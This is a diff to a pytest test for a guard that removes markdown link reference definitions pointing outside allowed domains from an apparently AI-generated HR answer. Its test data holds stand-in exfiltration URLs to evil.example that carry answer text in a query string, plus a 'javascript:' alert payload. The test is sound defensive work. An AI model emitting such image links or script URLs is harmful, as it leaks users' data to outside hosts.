@@ -110,11 +110,13 @@ def test_guard_keeps_links_with_space_before_an_allowed_destination():
 
 @pytest.mark.parametrize("dest", ["//evil.example/p.png?q=leave", "<//evil.example/p.png?q=leave>",
                                   "https://evil.example/p.png?q=leave", "javascript://harbourline.example/%0Aalert(1)"])
-def test_guard_checks_link_reference_definitions(dest):
+@pytest.mark.parametrize("sep", [" ", "\n", "\n   "])
+def test_guard_checks_link_reference_definitions(dest, sep):
     # "![x][r]" takes its URL from a "[r]: ..." line anywhere in the answer. A scheme relative URL
-    # there is not a bare URL, so it used to pass untouched and the image leaked the answer.
+    # there is not a bare URL, so it used to pass untouched and the image leaked the answer. CommonMark
+    # also takes a destination from the line below "[r]:", which the guard used to leave in place.
     for ref in ("![x][r]", "[the portal][r]", "![r]"):
-        answer = f"Leave is 18 days. {ref}\n\n[r]: {dest}\n\nAsk HR for more."
+        answer = f"Leave is 18 days. {ref}\n\n[r]:{sep}{dest}\n\nAsk HR for more."
         cleaned, removed = guard_answer(answer, allowed_domains=["harbourline.example"])
         assert "evil.example" not in cleaned and "javascript" not in cleaned
         assert "[r]:" not in cleaned and len(removed) == 1
